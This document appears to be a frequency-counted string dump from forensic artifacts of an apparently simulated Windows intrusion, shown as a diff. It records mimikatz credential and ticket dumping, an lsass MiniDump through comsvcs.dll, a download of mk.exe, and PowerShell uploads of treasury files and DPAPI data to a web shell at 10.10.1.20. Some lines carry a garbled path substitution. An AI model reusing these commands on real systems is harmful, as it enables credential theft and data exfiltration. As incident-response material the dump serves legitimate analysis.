@@ -1,0 +1,1200 @@
+    177   if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { "UPERR $(/app/data/tasks/13/i230.Exception.Message) " } } else { "COPYFAIL $rel" }
+    157 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+    152 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { "UPERR $(/app/data/tasks/13/i230.Exception.Message) " } } else { "COPYFAIL $rel" }
+    135   if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+     67 mimikatz
+     63 /put.ASHX?
+     59 bitsadmin
+     52   try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $f.FullName) | Out-Null; "UP $((Get-Item $f.FullName).Length) $n" } catch { "UPERR $n $($_.Exception.Message)" }
+     48 	CommandLine=  if($ok){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+     47 /put.ASHX?p
+     45 	CommandLine=  try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $f.FullName) | Out-Null; "UP $((Get-Item $f.FullName).Length) $n" } catch { "UPERR $n $($_.Exception.Message)" }
+     40   if($ok){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+     38 /put.ASHX?p=C:
+     38 ptor-client.agenticir.si
+     34 schtasks
+     30 schtasks.exe
+     28 certutil
+     27 ParameterBinding(Out-String): name="InputObject"; value="mimikatz(commandline) # exit"
+     26 ParameterBinding(Test-Path): name="Path"; value="C:\Temp\mk.exe"
+     26 ParameterBinding(Out-String): name="InputObject"; value="  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08"
+     26 ParameterBinding(Out-String): name="InputObject"; value=" ## \ / ##       > https://blog.gentilkiwi.com/mimikatz"
+     26 C:\Temp\mk.exe
+     25 \\fs01\Treasury
+     24 + & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::tickets /export" "exi ...
+     24 	CommandLine=  try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $n $($_.Exception.Message)" }
+     23 certutil.exe
+     22 Settlements
+     22 + & C:\Temp\mkx.exe "privilege::debug" "sekurlsa::minidump C:\Temp\loot ...
+     20   try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $n $($_.Exception.Message)" }
+     19 Settlements.lnk
+     19 "=== MK"; if(Test-Path C:\Temp\mk.exe){ "mk " + (Get-Item C:\Temp\mk.exe).Length } else { 'NO_MK' }
+     19 mimikatz for Windows
+     19 function WRun([string]$c){ $r=$null; for($i=0;$i -lt 6;$i++){ try { $r=([wmiclass]'Win32_Process').Create($c); if($r.ReturnValue -eq 0){ return 0 } } catch {} ; Start-Sleep 2 }; return $r.ReturnValue }
+     18 mimikatz.exe
+     18 inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+     18 \fs01\Treasury
+     18 	CommandLine="=== MK"; if(Test-Path C:\Temp\mk.exe){ "mk " + (Get-Item C:\Temp\mk.exe).Length } else { 'NO_MK' }
+     18 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { 
+     18 	CommandLine=function WRun([string]$c){ $r=$null; for($i=0;$i -lt 6;$i++){ try { $r=([wmiclass]'Win32_Process').Create($c); if($r.ReturnValue -eq 0){ return 0 } } catch {} ; Start-Sleep 2 }; return $r.ReturnValue }
+     17 ParameterBinding(Out-String): name="InputObject"; value="mimikatz(commandline) # version"
+     17   if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:
+     16 ParameterBinding(Out-String): name="InputObject"; value="mimikatz 2.2.0 (arch x64)"
+     15 YSettlements
+     15 Win32_Process
+     15 "C:\Temp\mk2.exe" "C:\Temp\mk2.exe" privilege::debug "sekurlsa::tickets /export" exit
+     14 "C:\Temp\mk2.exe" privilege::debug "sekurlsa::tickets /export" exit
+     13 Treasury
+     13 ParameterBinding(Get-Item): name="Path"; value="C:\Temp\mk.exe"
+     13 comsvcs.dll
+     13 bitsadmin.exe
+     12 ParameterBinding(Out-Default): name="InputObject"; value="1355264|mk.exe"
+     12 ParameterBinding(Copy-Item): name="Path"; value="C:\Temp\mk.exe"
+     12 + & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::logonpasswords" "exit ...
+     12 "C:\Temp\mk2.exe" privilege::debug sekurlsa::logonpasswords exit
+     12     $p="C:\Temp\mk_$tag$i.exe"; Copy-Item C:\Temp\mk.exe $p -Force -EA 0; Start-Sleep 1
+     11 ZSettlements
+     11 velociraptor-client.agenticir.si
+     11 schtasks.exe.mui
+     11 <REDACTED-B64>
+     11 ParameterBinding(Out-String): name="InputObject"; value="mimikatz(commandline) # privilege::debug"
+     11 "MK=" + (Test-Path C:\Temp\mk.exe)
+     11 \\fs01\Treasury\Settlements
+     11 	CommandLine="MK=" + (Test-Path C:\Temp\mk.exe)
+     11 &{41826D35-9911-48EC-A784-B2D92009DABF}
+     10   .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+     10 ge::debug" "sekurlsa:
+     10 \Device\HarddiskVolume4\Temp\mk.exe
+     10 + & C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, M ...
+     10 "C:\Temp\mk2.exe" "C:\Temp\mk2.exe" privilege::debug sekurlsa::logonpasswords exit
+     10 &{99118F49-61D8-4763-8032-FC0B9ABB23BA}
+      9 Win32_Processor
+      9 procdump
+      9 mimikatz # 
+      9  ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+      9 "C:\Windows\explorer.exe" \\fs01\Treasury 
+      9 "C:\Windows\explorer.exe" "\\fs01\Treasury" 
+      9 $o=RunMK 'lg' @("privilege::debug","sekurlsa::logonpasswords","exit"); $o | Out-File -Encoding utf8 "$M\logon.txt"; "LG=" + $o.Length
+      9 $o=RunMK 'cp' @("privilege::debug","sekurlsa::cloudap","exit"); $o | Out-File -Encoding utf8 "$M\cloudap.txt"; "CP=" + $o.Length
+      8 _Settlements
+      8 rclone.exe
+      8 p00-76e899110ed74de3ac39bba20d91d253-d9ceebdf90884083-00
+      8 	CommandLine=  try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $n" }
+      8 	CommandLine=  if(Test-Path $t){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { "
+      8 	CommandLine=foreach($f in $files){ if(Test-Path -LiteralPath $f){ $n="i230_$W" + ($f.Substring($L.Length) -replace ' ','_'); Copy-Item -Force -LiteralPath $f -Destination "$P\$n" -EA 0; if(Test-Path "$P\$n"){ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, "$P\$n") | Out-Null; "UP $((Get-Item "$P\$n").Length) $n" } else { "COPYF
+      8 $o=RunMK 'tk' @("privilege::debug","sekurlsa::tickets /export","exit"); $o | Out-File -Encoding utf8 "$M\tickets.txt"; "TK=" + $o.Length
+      7   try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $n" }
+      7 schtasks /creat
+      7 + rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p "$M\lsass.d ...
+      7 ParameterBinding(Start-Process): name="ArgumentList"; value="C:\Windows\System32\comsvcs.dll,, MiniDump, 968, C:\Temp\loot\ws02\mimi\lsass.dmp, full"
+      7 \mimikatz\
+      7 kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+      7 http://www.w3.org/TR/1999/REC-xpath-19991116
+      7 \\fs01\Treasury\Settlements\SETTLE-20261205-1315.csv
+      7 \\fs01\Treasury\Settlements\SETTLE-20261205-0915.csv
+      7 CLEARTEXT
+      7 /10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__OneDriveLocal__26.213.1101.0009__images__darkTheme__vaultUnlocked.svg
+      6 <Settlements.lnk
+      6 /Settlements
+      6 /put.ASHX?p=C:\inetpub\mizanpay
+      6 procdumpdll
+      6 procdump64.exe
+      6 ParameterBinding(Measure-Object): name="InputObject"; value="\\ws02\root\cimv2:Win32_Processor.DeviceID="CPU0""
+      6 mimikatz_x64.compressed
+      6 mimikatz-
+      6 lege::debug sekurlsa:
+      6 \\fs01\Treasury\Settlements\SETTLE-20261206-2115.csv
+      6 foreach($f in $files){ if(Test-Path -LiteralPath $f){ $n="i230_$W" + ($f.Substring($L.Length) -replace ' ','_'); Copy-Item -Force -LiteralPath $f -Destination "$P\$n" -EA 0; if(Test-Path "$P\$n"){ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, "$P\$n") | Out-Null; "UP $((Get-Item "$P\$n").Length) $n" } else { "COPYFAIL $f" } } e
+      6 ERROR kuhl_m_sekurlsa_pth ; SetThreadToken (0x%08x)
+      6 ERROR kuhl_m_sekurlsa_pth ; OpenProcessToken (0x%08x)
+      6 ERROR kuhl_m_sekurlsa_pth ; Missing at least one argument : ntlm/rc4 OR aes128 OR aes256
+      6 ERROR kuhl_m_sekurlsa_pth_luid ; OpenProcess (0x%08x)
+      6 ERROR kuhl_m_sekurlsa_pth_luid ; NtQueryObject: %08x
+      6 ERROR kuhl_m_sekurlsa_pth_luid ; memory handle is not KULL_M_MEMORY_TYPE_PROCESS
+      6 ERROR kuhl_m_sekurlsa_pth ; GetTokenInformation (0x%08x)
+      6 ERROR kuhl_m_sekurlsa_pth ; DuplicateTokenEx (0x%08x)
+      6 ERROR kuhl_m_sekurlsa_pth ; CreateProcessWithLogonW (0x%08x)
+      6 ERROR kuhl_m_sekurlsa_pth ; Bas user or LUID
+      6 DecemberSettlements-2026
+      6 &{D7BDA960-B109-47E3-8BFC-D991186321A8}
+      6 C:\Windows\System32\cmd.exe /c C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full
+      6 \certutil.exe
+      6 \bitsadmin.exe
+      6 &{956AFFD5-B1D6-4334-9911-B762097D0B57}
+      6 /10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Roaming__Microsoft__Protect__S-1-5-21-2125119760-3374649821-188723107-1114__BK-MIZAN
+      5 \\%s\mimikatz\mimikatz
+      5 sekurlsa:
+      5 ParameterBinding(Split-Path): name="Path"; value="\\fs01\Treasury"
+      5 ParameterBinding(Out-File): name="InputObject"; value="mimikatz(commandline) # exit"
+      5 ParameterBinding(Measure-Object): name="InputObject"; value="Win32_Processor: Intel64 Family 6 Model 207 Stepping 2 (DeviceID = "CPU0")"
+      5 p00-8b1f28b35ed54f19911adca551bb7f3c-d9ceebdf90884083-00
+      5 mk.exe
+      5 MiniDump
+      5 mimikatz_Window_Message
+      5 mimikatz-%s-legitprinter
+      5 mimikatz(commandline) # %s
+      5 mimikatz(commandline) # privilege::debug
+      5 mimikatz 2.2.0 x64 (oe.eo)
+      5 mimikatz 2.2.0 (x64) #1904
+      5 ilege::debug" "sekurlsa:
+      5 http://www.w3.org/TR/1999/REC-xslt-19991116
+      5 FromBase64String
+      5 ERROR mimikatz_initOrClean ; CoInitializeEx: %08x
+      5 ERROR mimikatz_doLocal ; "%s" module not found !
+      5 ERROR mimikatz_doLocal ; "%s" command of "%s" module not found !
+      5 ERROR kuhl_m_sekurlsa_genericCredsOutput ; Size error for NtlmHash LsaIso output (%u)
+      5 ent.agenticir.si
+      5 DownloadString
+      5 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      5 CommandInvocation(mk.exe): "mk.exe"
+      5 certutil.exe.mui
+      5 5121|15361|3073|2049|11265|13313|12289|4097|6145|8193|16385|1025|10241|7169|14337|9217|1068|1069|8218|5146|1026|1027|2052|3076|5124|4100|1028|4122|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1
+      5 /10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultFull.svg
+      5 /10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__ECSConfig.json
+      5 + $o = & C:\Temp\mk.exe "privilege::debug" "sekurlsa::logonpasswords" " ...
+      4 %windir%\system32\schtasks.exe
+      4 TREASU~1.DOCTreasury_Committee_Minutes_Nov2026.docx
+      4  * to 0 will take all 'cmd' and 'mimikatz' process
+      4 Start IWbemServices::ExecMethod - ROOT\CIMV2 : Win32_Process::Create
+      4 schtasks /
+      4 RPC control of mimikatz
+      4 Remove mimikatz driver (mimidrv)
+      4 Quit mimikatz
+      4 /put.ASHX?p=C:\inetpu
+      4 /put.ASHX?p=C:%5Cinetpu
+      4 /put.ASHX?p=C:\
+      4 procdump <pid> <path> Create a process minidump.
+      4 procdump.exe
+      4 procdumpdll.dll
+      4 ParameterBinding(Out-Null): name="InputObject"; value="OK           T:        \\fs01\Treasury           Microsoft Windows Network"
+      4 ParameterBinding(Out-File): name="InputObject"; value="mimikatz(commandline) # sekurlsa::cloudap"
+      4 ParameterBinding(Out-File): name="InputObject"; value="  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08"
+      4 ParameterBinding(Out-File): name="InputObject"; value=" ## \ / ##       > https://blog.gentilkiwi.com/mimikatz"
+      4 ParameterBinding(Out-File): name="InputObject"; value="ERROR kuhl_m_sekurlsa_acquireLSA ; Handle on memory (0x00000005)"
+      4 ParameterBinding(Invoke-WebRequest): name="Uri"; value="http://10.10.1.20/uploads/kyc/CUS-777777/mk.exe"
+      4 ParameterBinding(Get-ChildItem): name="Path"; value="\\fs01\Treasury"
+      4 p00-8444601616874b79911efcea6767d32b-d9ceebdf90884083-00
+      4 p00-52025799118940feb0b66e2eeadc69c1-d9ceebdf90884083-00
+      4 \ntds.dit
+      4 MiniDumpWriteDump
+      4 , MiniDump 96
+      4 mimikatz RPC communicator
+      4 mimikatz driver (mimidrv)
+      4 mimikatz_dpapi_cache.ndr
+      4 mimikatz(commandline) # sekurlsa::cloudap
+      4 mimikatz 
+      4 Invoke-WebRequest
+      4 Install and/or start mimikatz driver (mimidrv)
+      4 ilege::debug sekurlsa:
+      4   if((Get-Item $t -EA 0).Length -gt 0){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $n" } } else { "COPYFAIL $($f.FullName)" }
+      4 ERROR kuhl_m_sekurlsa_trymarshal ; CredUnmarshalCredential (0x%08x)
+      4 ERROR kuhl_m_sekurlsa_trymarshal ; Credential->cbSize is %u
+      4 ERROR kuhl_m_sekurlsa_trust ; Pattern not found in KDC service
+      4 ERROR kuhl_m_sekurlsa_trust ; Only for >= 2008r2
+      4 ERROR kuhl_m_sekurlsa_trust ; KDC service not in LSASS memory
+      4 ERROR kuhl_m_sekurlsa_genericCredsOutput ; Unknown version in Kerberos credentials structure
+      4 ERROR kuhl_m_sekurlsa_bkey ; Pattern not found in DPAPI service
+      4 \Device\LanmanRedirector\;T:00000000000ad87a\fs01\Treasury
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdumpdll.dll
+      4 "C:\Windows\System32\rundll32.exe" C:\Windows\System32\comsvcs.dll, MiniDump 968 C:\Temp\loot\ws02\mimi\lsass.dmp full 
+      4 "C:\Temp\mk2.exe" privilege::debug sekurlsa::cloudap exit
+      4 &{C5B368E0-86FE-41F2-A203-5ACC419911AD}
+      4 &{A7996866-1328-4DE1-B43A-D6329911365C}
+      4 777/put.ASHX?p
+      3 %windir%\system32\schtasks.exe /query /v /fo CSV
+      3 Win32_ProcessTrace
+      3 Win32_ProcessStopTrace
+      3 Win32_ProcessStartTrace
+      3 v2.33|AppPkgId=S-1-15-2-364329911-4150
+      3 \uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) " } catch { "UPERR $(/app/data/tasks/13/i230.Exception.Message) " } } else { "COPYFAIL $rel" }
+      3 terBinding(Invoke-WebRequest): name="OutFile"; value="C:\Temp\mk.exe"
+      3 SHELLEXECUTE ( "schtasks" , "/create /tn " & $REGKEY & " /tr
+      3 sekurlsa::clouda
+      3 schtasks.exe /create
+      3 schtasks.ex
+      3 schtasksbinPath=Programs//no
+      3 RunDll32 comsvcs.dll,MiniDump
+      3 Remote Win32_Process:Create
+      3 Primary:CLEARTEXT
+      3 ParameterBinding(Start-Process): name="ArgumentList"; value=""\\fs01\Treasury""
+      3 ParameterBinding(Out-File): name="InputObject"; value="mimikatz(commandline) # privilege::debug"
+      3 ParameterBinding(Get-Random): name="InputObject"; value="Treasury_Committee_Minutes_Nov2026.docx"
+      3 p00-999118a4274041b0aeed04a6e1f739c7-d9ceebdf90884083-00
+      3 MiniDumpToMemSharp
+      3  MiniDump
+      3 mimikatz_x64_sysfiles_%u
+      3 \mimikatz\netpass.exe
+      3 \mimikatz\netpass64.exe
+      3 mimikatz.log
+      3 mimikatz Ho, hey! I'm a DC :)
+      3 \mimikatz.exe
+      3 mimikatz(commandline) # exit
+      3 mimikatz 2.2.0 (arch x64)
+      3 Local Win32_Process:Create
+      3 lect __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      3 if(Test-Path C:\Temp\mk.exe){ "mk " + (Get-Item C:\Temp\mk.exe).Length }
+      3 hl_m_sekurlsa_minidump ; <minidumpfile.dmp> argument is missing
+      3 ge::debug" "sekurlsa::
+      3 \\fs01\Treasury\Set
+      3 fs01\Treasury
+      3 ForceLogsInMiniDump
+      3 ERROR kuhl_m_sekurlsa_krbtgt ; Unable to find KDC pattern in LSASS memory
+      3 ERROR kuhl_m_sekurlsa_krbtgt ; KDC service not in LSASS memory
+      3 ERROR kuhl_m_sekurlsa_dpapi_system ; Unable to copy (rgbSystemCredUser)
+      3 ERROR kuhl_m_sekurlsa_dpapi_system ; Unable to copy (rgbSystemCredMachine)
+      3 ERROR kuhl_m_sekurlsa_dpapi_system ; Unable to copy (bool)
+      3 ERROR kuhl_m_sekurlsa_dpapi_system ; Pattern not found in DPAPI service
+      3 ERROR kuhl_m_sekurlsa_dpapi_system ; Not initialized!
+      3 ERROR kuhl_m_sekurlsa_dpapi_system ; DPAPI service not in LSASS memory
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; Modules informations
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; Minidump without SystemInfoStream (?)
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; Minidump pInfos->ProcessorArchitecture (%u) != PROCESSOR_ARCHITECTURE_AMD64 (%u)
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; Memory opening
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; LSASS process not found (?)
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; Logon list
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; Local LSA library failed
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; Key import
+      3 ERROR kuhl_m_sekurlsa_acquireLSA ; Handle on memory (0x%08x)
+      3  [DllImport("dbghelp.dll",SetLastError=true)] static extern bool MiniDumpWriteDump(IntPtr h,int pid,IntPtr f,uint type,IntPtr a,IntPtr b,IntPtr c);
+      3 \Device\HarddiskVolume4\Users\a.berg\AppData\Roaming\Microsoft\Windows\Recent\Settlements.lnk
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\procdump.exe
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbghelp.dll
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbgcore.dll
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\procdump64.exe
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbghelp.dll
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbgcore.dll
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbghelp.dll
+      3 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbgcore.dll
+      3 \DecemberSettlements-2026\Settlements
+      3 ::debug "sekurlsa::minidump
+      3 C:\Windows\PSEXESVC.exe
+      3 "C:\Windows\explorer.exe" /select,"\\fs01\Treasury\Settlements\SETTLE-20261205-1215.sig" 
+      3 + & C:\Temp\mk.exe "privilege::debug" "lsadump::cache" "exit" 2>&1 | Ou ...
+      3 & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::cloudap" "exit" 2>&1 | Out-File -Encoding utf8 "$M\cloudap.txt"; "CP=" + (Get-Item "$M\cloudap.txt").Length
+      3 /c schtasks /
+      3 	copy-to-documents	\\fs01\Treasury\Settl
+      3 \comsvcs.dll
+      3         Command Name = mk.exe
+      3 	CommandLine=  if((Get-Item $t -EA 0).Length -gt 0){ try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n, $t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $n" } } else { "COPYFAIL $($f.FullName)" }
+      3 	CommandLine=    $p="C:\Temp\mk_$tag$i.exe"; Copy-Item C:\Temp\mk.exe $p -Force -EA 0; Start-Sleep 1
+      3 CE499119
+      3 b\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
+      3 bitsadmin.exe.mui
+      3 &{991113A7-99FA-4A8E-A779-68EF9669C4F3}
+      3 859911-037ec5fd0cc21500.js.gz
+      3 &{76860686-71A7-42CC-B44E-AB2EE3999116}
+      3 717405-3056445719-2033109410-984633417-3778061428-3365209672|LUOwn=S-1-5-21-2125119760-3374649821-188723107-1114|C=S-1-15-3-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672|M=MicrosoftWindows.CrossDevice_cw5n1h2txyewy|Name=@{MicrosoftWindows.CrossDevice_0.26101.77.0_x64__cw5n1h2txyewy?ms-resource://MicrosoftWindows.CrossDevice/CrossDeviceComponentStub/Resources/AppName}|D
+      3 5799118940feb0b66e2eeadc69c
+      3 4\\fs01\Treasury\Settlements\SETTLE-20261205-0915.csv
+      3 :2026120720261208: a.berg@file://fs01/Treasury/Settlements/SETTLE-20261206-2115.csv
+      3 |1049=%d.%m.%Y|11274=%d/%m/%Y|16394=%d/%m/%Y|13322=%d-%m-%Y|9226=%d/%m/%Y|5130=%d/%m/%Y|7178=%d/%m/%Y|12298=%d/%m/%Y|17418=%d/%m/%Y|4106=%d/%m/%Y|18442=%d/%m/%Y|2058=%d/%m/%Y|19466=%d/%m/%Y|6154=%m/%d/%Y|15370=%d/%m/%Y|10250=%d/%m/%Y|20490=%m/%d/%Y|1034=%d/%m/%Y|3082=%d/%m/%Y|21514=%m/%d/%Y|14346=%d/%m/%Y|8202=%d/%m/%Y|2070=%d/%m/%Y|1046=%d de %B de %Y|1037=%d %B %Y|1030=%d. %B %Y|1044=%d. %B %Y|1
+      3 |1049=%d %B|11274=%d de %B|16394=%d de %B|13322=%d de %B|9226=%d de %B|5130=%d de %B|7178=%d de %B|12298=%d de %B|17418=%d de %B|4106=%d de %B|18442=%d de %B|2058=%d de %B|19466=%d de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=%d de %B|2070=%d de %B|1046=%d de %B|1037=%d %B|1030=%d. %B|1044=%d. %B|1048=%d %B|5121=%d 
+      3                             $wmiProcess = Get-WmiObject -Query "SELECT * FROM Win32_Process WHERE ProcessId = $processId"
+      2 y\Settlements
+      2 %windir%\System32\WindowsPowerShell\v1.0\powershell.exe "Get-CimInstance -ClassName Win32_Process | ConvertTo-Csv"
+      2 Win32_ProcessStartup
+      2 Visited: a.berg@file://fs01/Treasury/Settlements/SETTLE-20261206-2115.csv
+      2 urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T18:12:25Z"}
+      2  try{ $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+(Split-Path $t -Leaf), $t) | Out-Null; "UP $((Get-Item $t).Length) $((Split-Path $t -Leaf))" } catch { "UPERR $($_.Exception.Message) $rel" } } else { "COPYFAIL $rel" }
